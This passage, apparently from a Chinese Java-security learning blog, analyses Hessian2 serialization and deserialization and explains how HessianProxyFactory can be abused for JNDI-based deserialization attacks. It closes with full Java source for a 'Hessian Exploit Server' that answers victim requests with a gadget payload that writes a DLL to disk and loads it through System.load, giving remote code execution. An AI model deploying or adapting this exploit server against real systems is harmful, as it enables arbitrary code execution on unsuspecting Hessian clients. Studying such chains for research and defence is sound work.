+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777689222052-244126bc-29d0-4bfe-8db1-5eaa6b47ef7d.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>这里最终还是会调用到com.caucho.hessian.io.SerializerFactory#getSerializer<img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777689300478-fe1acb0a-054a-472a-8a2f-07705e387103.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>逻辑和之前是一样的</p>
+<p>回到com.caucho.hessian.io.Serializer#writeObject</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777689388333-ac636915-a2dc-47dd-b3b0-d733ae7a0613.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>这里的com.caucho.hessian.io.AbstractHessianOutput#writeObjectBegin会有所不同</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777689409660-68bc6f42-0566-4366-b06d-5cb6955d33b7.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<ul><li>&lt;font style="color:rgb(80, 80, 92);"&gt;如果这个类名（type）&lt;/font&gt;<strong>&lt;font style="color:rgb(80, 80, 92);"&gt;之前发过&lt;/font&gt;</strong>&lt;font style="color:rgb(80, 80, 92);"&gt;，就只发一个整数编号（引用 ID），省流量。&lt;/font&gt;</li><li>&lt;font style="color:rgb(80, 80, 92);"&gt;如果这个类名&lt;/font&gt;<strong>&lt;font style="color:rgb(80, 80, 92);"&gt;第一次出现&lt;/font&gt;</strong>&lt;font style="color:rgb(80, 80, 92);"&gt;，就发一个标记 C 加上完整的类名字符串。&lt;/font&gt;</li></ul>
+<font style="color:rgb(80, 80, 92);">这里自定义类默认情况下会在601行写入第一个字节C，最后返回-1，</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777689484562-1c0b4c36-8be3-4c39-a43b-f87619ef0e67.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777689576365-f38cfbc1-4c7e-4571-b294-49374c24a010.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>进入Hessian2的序列化逻辑</p>
+<p>这里会先写入属性数量和属性名，而属性值会在com.caucho.hessian.io.UnsafeSerializer#writeInstance中写入</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777689630781-737f8250-af5e-4465-8439-91f0d65433e1.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h3 id="反序列化逻辑">反序列化逻辑<a class="anchor" href="#反序列化逻辑" aria-hidden="true">#</a></h3>
+<p>也是通过switch判断类型，只不过这里第一个字节是C</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777689963811-7c9dfca8-1780-4e1c-9581-872cdf9ba496.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>先获取属性名和属性数量，获取反序列化器，获取反序列化器的逻辑和之前是一样的，之后开始还原属性，但不设置值</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777690152976-9418d836-d2d9-411f-addf-4947bfd1271e.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer">&lt;font style="color:rgb(80, 80, 92);"&gt;最后会把还原好的属性通过ObjectDefinition进行包装，并put进_classDefs。&lt;/font&gt;<img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777690238676-892a1163-e5ce-40f8-93cb-61bbb636e504.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>步入com.caucho.hessian.io.Hessian2Input#readObject()</p>
+<p>这里的逻辑和hessian1很类似，区别在于hessian2中自定义对象不会被当做Map了</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777690314261-3ab7c221-8487-49d5-ba0b-4f4150dcd8c3.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>我们来看HashMap的反序列化处理</p>
+<p>HashMap进入的H分支</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777690423450-3374b84f-35b5-4f70-ae14-1023e4507ef9.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>最终依旧走到map.put</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777690476819-a52bb9cd-fc8b-43b8-b945-a45094bf30e7.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h1 id="利用链总结">利用链总结<a class="anchor" href="#利用链总结" aria-hidden="true">#</a></h1>
+<p>分析一下hessian各个利用链的部分原理和利用手法</p>
+<h2 id="hessianproxyfactory">HessianProxyFactory<a class="anchor" href="#hessianproxyfactory" aria-hidden="true">#</a></h2>
+<p>在高版本JDK的JNDI绕过中，我们通常都会利用到本地工厂类，也就是ObjectFactory，将JNDI转换成JDBC连接，从而加载我们的远程恶意类。</p>
+<p>在Hessian中也有一个实现了ObjectFactory的类：com.caucho.hessian.client.HessianProxyFactory</p>
+<p>在获取实现类的时候会去创建一个动态代理</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777691201885-689431db-b31b-43a6-b49e-53f5a9b7786f.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>在这个动态代理中允许我们设置一个URL</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777691223196-748a2109-8f52-46eb-bf57-5f6e2fb1db79.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>有Proxy就有invoke</p>
+<p>在com.caucho.hessian.client.HessianProxy的invoke中会向我们设置的URL请求hessian序列化数据，之后调用Hessian反序列化，最终走到Map.put触发漏洞</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777691475772-874e335f-9de1-4989-936a-c2030ace07c6.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h3 id="exp">EXP<a class="anchor" href="#exp" aria-hidden="true">#</a></h3>
+<p>后续药更换利用链只需要更改利用链那部分的逻辑生成不同的字节码就可以了</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package com.test.gadget.jndi;
+
+import com.caucho.hessian.io.Hessian2Input;
+import com.sun.net.httpserver.HttpExchange;
+import com.sun.net.httpserver.HttpHandler;
+import com.sun.net.httpserver.HttpServer;
+import com.test.gadget.HashMap_ProxyLazyValue;
+import tools.IOTools;
+
+import java.io.IOException;
+import java.io.InputStream;
+import java.io.OutputStream;
+import java.net.InetSocketAddress;
+
+
+/**
+ * 利用链为写 dll/so ，然后 System.load
+ */
+public class HessianServer implements Runnable{
+    public static void main(String[] args) throws Exception {
+        start(8076);
+    }
+
+    public static void start(int port) throws Exception {
+        HttpServer server = HttpServer.create(new InetSocketAddress(&quot;0.0.0.0&quot;, port), 0);
+
+        server.createContext(&quot;/hessian&quot;, new ExploitHandler());
+
+        server.start();
+        System.out.println(&quot;[+] Hessian Exploit Server started on port &quot; + port);
+    }
+
+    @Override
+    public void run() {
+        try {
+            start(8076);
+        } catch (Exception e) {
+            throw new RuntimeException(e);
+        }
+    }
+
+    static class ExploitHandler implements HttpHandler {
+        @Override
+        public void handle(HttpExchange exchange) throws IOException {
+            System.out.println(&quot;\n[*] Received Hessian request from victim!&quot;);
+
+            // 读取请求 (用于调试)
+            InputStream is = exchange.getRequestBody();
+            Hessian2Input input = new Hessian2Input(is);
+
+            try {
+                // Hessian 调用格式
+                String method = input.readMethod();
+                System.out.println(&quot;    Method: &quot; + method);
+
+                // 读取参数 (如果有)
+                int argCount = input.readMethodArgLength();
+                System.out.println(&quot;    Arg count: &quot; + argCount);
+
+                for (int i = 0; i &lt; argCount; i++) {
+                    Object arg = input.readObject();
+                    System.out.println(&quot;    Arg[&quot; + i + &quot;]: &quot; + arg);
+                }
+
+            } catch (Exception e) {
+                System.out.println(&quot;    (Error reading request: &quot; + e.getMessage() + &quot;)&quot;);
+            }
+
+            // 利用链
+            byte[] bytes = IOTools.readFile(&quot;dynamic.dll&quot;);
+            String filename = &quot;D:/1tmp/111.dll&quot;;
+            byte[] body = null;
+            try {
+                body = (byte[]) HashMap_ProxyLazyValue.writeAndLoadLib(filename, bytes);
+            } catch (Exception e) {
+                throw new RuntimeException(e);
+            }
+            System.out.println(&quot;[+] Sending Hessian payload...&quot;);
+
+            byte[] header = &quot;HabF&quot;.getBytes();
+
+            byte[] payload = new byte[header.length + body.length];
+
+            System.arraycopy(header, 0, payload, 0, header.length);
+            System.arraycopy(body, 0, payload, header.length, body.length);
+
+            // 设置响应头
+            exchange.sendResponseHeaders(200, payload.length);
+
+            // 返回恶意 payload
+            OutputStream os = exchange.getResponseBody();
+            os.write(payload);
+
+            System.out.println(&quot;[+] Payload sent!&quot;);
+        }
+    }
+}</code></pre></figure>
+  </div>
+  <div class="pager"><a class="pager-item prev" href="mivc45vei9cilvta.html"><span>← 更新一篇</span><b>类型转换攻击：由Java中的“幽灵比特”引发的新型威胁</b></a><a class="pager-item next" href="qbep5soh5dygrii7.html"><span>更早一篇 →</span><b>软链接相关</b></a></div>
+</article>
+<aside class="toc-wrap"><div class="toc" id="toc"><p class="toc-title">本页目录</p><ul><li class="toc-l2"><a href="#依赖">依赖</a></li><li class="toc-l2"><a href="#远程调用过程分析">远程调用过程分析</a></li><li class="toc-l3"><a href="#client">Client</a></li><li class="toc-l3"><a href="#server">Server</a></li><li class="toc-l2"><a href="#hessian1">Hessian1</a></li><li class="toc-l3"><a href="#序列化逻辑">序列化逻辑</a></li><li class="toc-l3"><a href="#ltfont-stylecolorrgb80-80-92gt反序列化逻辑ltfontgt">&amp;lt;font style=&quot;color:rgb(80, 80, 92);&quot;&amp;gt;反序列化逻辑&amp;lt;/font&amp;gt;</a></li><li class="toc-l2"><a href="#hessian2">Hessian2</a></li><li class="toc-l3"><a href="#序列化逻辑-1">序列化逻辑</a></li><li class="toc-l3"><a href="#反序列化逻辑">反序列化逻辑</a></li><li class="toc-l2"><a href="#hessianproxyfactory">HessianProxyFactory</a></li><li class="toc-l3"><a href="#exp">EXP</a></li></ul><a class="toc-top" href="#top">↑ 回到顶部</a></div></aside>
+</main>
+<footer class="footer">
+  <div class="footer-wave" aria-hidden="true">
+    <svg viewBox="0 0 1440 60" preserveAspectRatio="none"><path d="M0,32 C240,4 420,56 700,34 C960,14 1180,54 1440,26 L1440,60 L0,60 Z"/></svg>
+  </div>
+  <div class="footer-inner">
+    <div class="footer-brand">
+      <span class="brand-mark"><svg viewBox="0 0 32 32" width="26" height="26" aria-hidden="true"><defs><linearGradient id="lg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#3aa9f0"/><stop offset="1" stop-color="#ff7fb0"/></linearGradient></defs><path d="M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z" fill="url(#lg)"/><path d="M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z" fill="url(#lg)"/><circle cx="13.1" cy="17.6" r="2.2" fill="#fff"/><circle cx="18.9" cy="17.6" r="2.2" fill="#fff"/><circle cx="13.1" cy="18.1" r="1.1" fill="#161d33"/><circle cx="18.9" cy="18.1" r="1.1" fill="#161d33"/><path d="M16 20.6l.9 1.1-.9 1.1-.9-1.1z" fill="#fff"/></svg></span>
+      <div><b>月笔记</b><p>moon 的 Java 安全学习笔记：反序列化、利用链、代码审计、内存马、RASP 与 Web 安全实战。</p></div>
+    </div>
+    <div class="footer-links">
+      <a href="../notes/index.html">全部笔记</a>
+      <a href="../about.html">关于本站</a>
+      <a href="https://www.yuque.com/jiangyueshi-xoot8/eptvim" target="_blank" rel="noopener noreferrer">语雀原站 ↗</a>
+      <a href="../feed.xml">RSS</a>
+    </div>
+    <p class="footer-meta">© 2026 moon · 由 <code>build.py</code> 生成 · 笔记同步自语雀</p>
+  </div>
+  <div class="footer-cat" aria-hidden="true">
+  <svg viewBox="0 0 132 104">
+    <defs>
+      <linearGradient id="fcf" x1="0" y1="0" x2="0.8" y2="1">
+        <stop offset="0" stop-color="#2b3155"/><stop offset="1" stop-color="#12162c"/>
+      </linearGradient>
+    </defs>
+    <path d="M36 46 27 14l26 12z" fill="url(#fcf)"/>
+    <path d="M96 46 105 14 79 26z" fill="url(#fcf)"/>
+    <path d="M38 43 33 22l18 9z" fill="#ff9cc0"/>
+    <path d="M94 43 99 22 81 31z" fill="#ff9cc0"/>
+    <path d="M66 26c-24 0-41 17-41 38 0 21 18 34 41 34s41-13 41-34c0-21-17-38-41-38z" fill="url(#fcf)"/>
+    <g class="fc-eyes">
+      <ellipse cx="49" cy="60" rx="10.5" ry="11.5" fill="#fff"/>
+      <ellipse cx="83" cy="60" rx="10.5" ry="11.5" fill="#fff"/>
+      <ellipse cx="49" cy="62" rx="6.4" ry="7.4" fill="#1b2038"/>
+      <ellipse cx="83" cy="62" rx="6.4" ry="7.4" fill="#1b2038"/>
+      <circle cx="51.6" cy="57.4" r="2.3" fill="#dff4ff"/>
+      <circle cx="85.6" cy="57.4" r="2.3" fill="#dff4ff"/>
+    </g>
+    <circle cx="31" cy="76" r="6" fill="#ff8fc0" opacity=".45"/>
+    <circle cx="101" cy="76" r="6" fill="#ff8fc0" opacity=".45"/>
+    <path d="M66 74l4.2 3.6-4.2 3.6-4.2-3.6z" fill="#ff7fb0"/>
+    <path d="M28 68H16M30 76l-11 3M104 68h12M102 76l11 3" fill="none" stroke="#4a5074" stroke-width="2" stroke-linecap="round"/>
+    <ellipse cx="50" cy="97" rx="12" ry="6" fill="#1a1f39"/>
+    <ellipse cx="82" cy="97" rx="12" ry="6" fill="#1a1f39"/>
+  </svg>
+</div>
+</footer>
+<button class="to-top" id="toTop" type="button" aria-label="回到顶部">↑</button>
+<div class="search-modal" id="searchModal" hidden>
+  <div class="sm-backdrop" data-search-close></div>
+  <div class="sm-panel" role="dialog" aria-modal="true" aria-label="站内搜索">
+    <div class="sm-input-row">
+      <span class="sm-icon"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l4 4"/></svg></span>
+      <input id="searchInput" type="text" placeholder="搜索标题、分类或正文…" autocomplete="off" spellcheck="false">
+      <kbd>Esc</kbd>
+    </div>
+    <div class="sm-results" id="searchResults"></div>
+    <div class="sm-foot"><span><kbd>↑</kbd><kbd>↓</kbd> 选择</span><span><kbd>Enter</kbd> 打开</span><span id="searchHint">全文检索</span></div>
+  </div>
+</div>
+<script src="../assets/app.js" defer></script>
+</body>
+</html>
